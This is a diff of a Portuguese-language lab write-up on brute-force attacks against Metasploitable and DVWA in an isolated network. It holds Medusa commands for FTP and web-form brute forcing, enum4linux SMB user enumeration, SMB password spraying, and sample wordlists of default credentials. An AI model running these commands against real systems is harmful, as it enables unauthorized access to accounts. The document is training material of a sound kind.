@@ -21,7 +21,7 @@ Ambas as máquinas foram configuradas em rede interna (Host-Only), o que garante
 Antes de rodar os comandos, criei listas simples de usuários e senhas diretamente pelo terminal do Kali Linux para simular um cenário onde o atacante testa combinações comuns ou credenciais padrão.
 <br><br>
 
-bash
+```bash
 cat << EOF > usuarios.txt
 admin
 msfadmin
@@ -38,13 +38,16 @@ msfadmin
 qwerty
 12345
 EOF
+```
+
 Força Bruta no serviço FTP
 Com o ambiente rodando e o IP da máquina alvo identificado como 192.168.56.101, comecei testando o protocolo FTP na porta 21.
 
 Como ele transmite dados em texto claro e estava sem bloqueio de tentativas, o Medusa conseguiu testar todas as combinações das minhas listas usando 4 threads simultâneas para agilizar o processo.
 
-
+```bash
 medusa -h 192.168.56.101 -U usuarios.txt -P senhas.txt -M ftp -t 4
+```
 Ataque em Formulário Web (DVWA)
 Para testar aplicações web, utilizei o DVWA hospedado no Metasploitable configurado no nível de segurança baixo.
 
@@ -52,8 +55,10 @@ Como formulários funcionam via requisições HTTP, inspecionei o código da pá
 
 Passei essas informações para o Medusa substituir as variáveis pelas minhas listas e identificar o acerto assim que a mensagem de erro deixasse de aparecer.
 
-
+```bash
 medusa -h 192.168.56.101 -U usuarios.txt -P senhas.txt -M http -m DIR:/dvwa/login.php -m FORM:"username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Login failed"
+```
+
 Enumeração e Password Spraying em SMB
 O protocolo SMB é muito usado para compartilhamento de arquivos na rede e costuma ser um alvo frequente em ambientes corporativos.
 
@@ -61,10 +66,12 @@ Em vez de testar várias senhas para um único usuário, apliquei a técnica de 
 
 Primeiro validei os usuários existentes na máquina usando o enum4linux e depois rodei o Medusa passando uma senha fixa com o parâmetro em minúsculo.
 
-
+```bash
 enum4linux -U 192.168.56.101
 
 medusa -h 192.168.56.101 -U usuarios.txt -p msfadmin -M smbnt
+```
+
 Como Prevenir e Mitigar esses Ataques
 Entender como o ataque funciona deixa claro o que precisa ser feito para proteger um ambiente real.
 
